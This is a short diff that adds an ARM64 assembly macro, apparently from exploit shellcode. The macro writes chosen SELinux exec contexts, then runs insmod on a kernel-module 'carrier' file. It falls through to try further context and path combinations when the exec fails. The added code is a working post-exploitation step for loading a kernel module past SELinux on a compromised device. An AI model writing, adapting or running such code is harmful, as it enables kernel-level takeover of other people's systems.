@@ -255,3 +255,36 @@
     mov x8, #SYS_openat
     svc 0
 .endm
+
+// Fork-chain grandchild helper: best-effort SELinux exec-context write, then
+// execve the insmod binary with the ko carrier path. Falls through when the
+// execve fails so the next (context, path) combo can be tried.
+.macro try_exec ctxlbl, ctxend, exelbl
+    mov x0, -100
+    adr x1, attr_exec
+    movl x2, (O_WRONLY|O_CLOEXEC)
+    mov x8, #SYS_openat
+    svc 0
+    cmp x0, #0
+    b.mi 99f
+    mov x25, x0
+    adr x1, \ctxlbl
+    adr x2, \ctxend
+    sub x2, x2, x1
+    mov x8, #SYS_write
+    svc 0
+    mov x0, x25
+    mov x8, #SYS_close
+    svc 0
+99:
+    adr x1, \exelbl
+    str x1, [sp]
+    adr x1, ko_target
+    str x1, [sp, 8]
+    str xzr, [sp, 16]
+    adr x0, \exelbl
+    mov x1, sp
+    mov x2, xzr
+    mov x8, #SYS_execve
+    svc 0
+.endm
